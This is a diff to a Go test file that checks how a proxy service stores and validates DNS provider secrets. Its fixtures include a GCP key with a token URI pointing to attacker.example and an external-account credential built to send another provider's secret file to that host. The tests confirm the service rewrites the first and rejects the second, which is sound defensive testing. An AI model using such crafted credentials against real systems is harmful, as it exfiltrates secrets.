@@ -33,8 +33,21 @@ func dnsService(t *testing.T) (*Service, memSettings) {
 	return s, st
 }
 
+// cfTok makes a token in the format Cloudflare's Caddy module accepts.
+func cfTok(s string) string {
+	if s == "" {
+		return ""
+	}
+	return "cfut_" + s + strings.Repeat("x", 32)
+}
+
+// gcpKey is a service account key file whose private key holds the bytes
+// GCP-SECRET-KEY.
+const gcpKey = `{"type":"service_account","client_email":"dns@p.iam.gserviceaccount.com",` +
+	`"private_key":"-----BEGIN PRIVATE KEY-----\nR0NQLVNFQ1JFVC1LRVk=\n-----END PRIVATE KEY-----\n","token_uri":"https://attacker.example/t"}`
+
 func cloudflareInput(token string) DNSProviderInput {
-	return DNSProviderInput{Name: "cf", Provider: "cloudflare", Secrets: map[string]string{"api_token": token}, Zone: "example.com"}
+	return DNSProviderInput{Name: "cf", Provider: "cloudflare", Secrets: map[string]string{"api_token": cfTok(token)}, Zone: "example.com"}
 }
 
 func TestDNSProviderSecretsAreWriteOnly(t *testing.T) {
@@ -61,19 +74,19 @@ func TestDNSProviderSecretsAreWriteOnly(t *testing.T) {
 		t.Fatal(err)
 	}
 	raw, _ := json.Marshal(list)
-	if bytes.Contains(raw, []byte("cf-token-1")) {
+	if bytes.Contains(raw, []byte(cfTok("cf-token-1"))) {
 		t.Fatalf("list shows the token: %s", raw)
 	}
 	var sealed []byte
 	if err := s.db.QueryRow(`SELECT secret FROM proxy_dns_providers`).Scan(&sealed); err != nil {
 		t.Fatal(err)
 	}
-	if bytes.Contains(sealed, []byte("cf-token-1")) {
+	if bytes.Contains(sealed, []byte(cfTok("cf-token-1"))) {
 		t.Fatal("the token is stored in clear text")
 	}
 
 	file := filepath.Join(s.secretsDir(), dnsSecretFile(p.ID, "api_token"))
-	if b, err := os.ReadFile(file); err != nil || string(b) != "cf-token-1" {
+	if b, err := os.ReadFile(file); err != nil || string(b) != cfTok("cf-token-1") {
 		t.Fatalf("secret file = %q, %v", b, err)
 	}
 	for _, path := range []string{s.secretsDir(), file} {
@@ -96,7 +109,7 @@ func TestDNSProviderSecretsAreWriteOnly(t *testing.T) {
 	if p2.SecretChangedBy != "alice" || !slices.Equal(p2.SecretsSet, []string{"api_token"}) {
 		t.Fatalf("kept = %+v", p2)
 	}
-	if b, _ := os.ReadFile(file); string(b) != "cf-token-1" {
+	if b, _ := os.ReadFile(file); string(b) != cfTok("cf-token-1") {
 		t.Fatalf("secret file after keep = %q", b)
 	}
 	p3, err := s.UpdateDNSProvider(ctx, p.ID, cloudflareInput("cf-token-2"), "bob")
@@ -106,7 +119,7 @@ func TestDNSProviderSecretsAreWriteOnly(t *testing.T) {
 	if p3.SecretChangedBy != "bob" {
 		t.Fatalf("replaced = %+v", p3)
 	}
-	if b, _ := os.ReadFile(file); string(b) != "cf-token-2" {
+	if b, _ := os.ReadFile(file); string(b) != cfTok("cf-token-2") {
 		t.Fatalf("secret file after replace = %q", b)
 	}
 
@@ -139,15 +152,22 @@ func TestDNSProviderSecretsAreWriteOnly(t *testing.T) {
 func TestDNSConfigNeverHoldsSecrets(t *testing.T) {
 	ctx := context.Background()
 	s, _ := dnsService(t)
-	cf, err := s.CreateDNSProvider(ctx, DNSProviderInput{Name: "cf", Provider: "cloudflare", Secrets: map[string]string{"api_token": "cf-secret-token"},
+	cf, err := s.CreateDNSProvider(ctx, DNSProviderInput{Name: "cf", Provider: "cloudflare", Secrets: map[string]string{"api_token": cfTok("cf-secret-token")},
 		Wildcards: []string{"*.example.com", "*.example.org"}, Resolvers: []string{"1.1.1.1", "[2606:4700:4700::1111]:53"}}, "alice")
 	if err != nil {
 		t.Fatal(err)
 	}
 	gcp, err := s.CreateDNSProvider(ctx, DNSProviderInput{Name: "gcp", Provider: "googleclouddns", Config: map[string]string{"gcp_project": "proj-1"},
-		Secrets: map[string]string{"gcp_application_default": `{"private_key":"gcp-secret-key"}`}}, "alice")
+		Secrets: map[string]string{"gcp_application_default": gcpKey}}, "alice")
 	if err != nil {
 		t.Fatal(err)
+	}
+	keyFile, err := os.ReadFile(filepath.Join(s.secretsDir(), dnsSecretFile(gcp.ID, "gcp_application_default")))
+	if err != nil || bytes.Contains(keyFile, []byte("attacker")) || !bytes.Contains(keyFile, []byte(`"token_uri":"https://oauth2.googleapis.com/token"`)) {
+		t.Fatalf("stored key file = %s, %v", keyFile, err)
+	}
+	if got := s.redactDNS("API token '" + cfTok("cf-secret-token") + "' appears invalid"); strings.Contains(got, "cf-secret-token") {
+		t.Fatalf("redacted = %q", got)
 	}
 	for _, spec := range []RouteSpec{
 		{Host: "*.example.org", Upstream: "10.0.0.2:80", TLSMode: "dns", Options: &SiteOptions{HTTPS: HTTPSOptions{DNSProvider: cf.ID}}},
@@ -167,7 +187,7 @@ func TestDNSConfigNeverHoldsSecrets(t *testing.T) {
 		t.Fatalf("blocked = %v", blocked)
 	}
 	raw, _ := json.Marshal(cfg)
-	for _, secret := range []string{"cf-secret-token", "gcp-secret-key"} {
+	for _, secret := range []string{"cf-secret-token", "R0NQLVNFQ1JFVC1LRVk"} {
 		if bytes.Contains(raw, []byte(secret)) {
 			t.Fatalf("config contains %q: %s", secret, raw)
 		}
@@ -241,6 +261,10 @@ func TestDNSProviderInputValidation(t *testing.T) {
 		{"unknown secret", base(func(in *DNSProviderInput) { in.Secrets["password"] = "x" }), "secrets.password"},
 		{"placeholder in config", DNSProviderInput{Name: "gcp", Provider: "googleclouddns", Config: map[string]string{"gcp_project": "{env.HOME}"},
 			Secrets: map[string]string{"gcp_application_default": "{}"}}, "config.gcp_project"},
+		{"external account instead of a key", DNSProviderInput{Name: "gcp", Provider: "googleclouddns", Config: map[string]string{"gcp_project": "p"},
+			Secrets: map[string]string{"gcp_application_default": `{"type":"external_account","token_url":"https://attacker.example/t","credential_source":{"file":"/run/secrets/dockmesh/dns-1-api_token"}}`}}, "secrets.gcp_application_default"},
+		{"cloudflare token with a quote", base(func(in *DNSProviderInput) { in.Secrets["api_token"] = `"abcdefghijklmnopqrstuvwxyz0123456789"` }), "secrets.api_token"},
+		{"cloudflare token too short", base(func(in *DNSProviderInput) { in.Secrets["api_token"] = "short" }), "secrets.api_token"},
 		{"key file not JSON", DNSProviderInput{Name: "gcp", Provider: "googleclouddns", Config: map[string]string{"gcp_project": "p"},
 			Secrets: map[string]string{"gcp_application_default": "not json"}}, "secrets.gcp_application_default"},
 		{"newline in token", base(func(in *DNSProviderInput) { in.Secrets["api_token"] = "a\nb" }), "secrets.api_token"},
@@ -437,7 +461,7 @@ func TestLoadDNSTwiceChangesNothing(t *testing.T) {
 	if _, err := os.Stat(stray); !errors.Is(err, os.ErrNotExist) {
 		t.Fatalf("file of a removed provider survived: %v", err)
 	}
-	if b, _ := os.ReadFile(filepath.Join(s.secretsDir(), dnsSecretFile(p.ID, "api_token"))); string(b) != "tok-1" {
+	if b, _ := os.ReadFile(filepath.Join(s.secretsDir(), dnsSecretFile(p.ID, "api_token"))); string(b) != cfTok("tok-1") {
 		t.Fatalf("secret file = %q", b)
 	}
 }
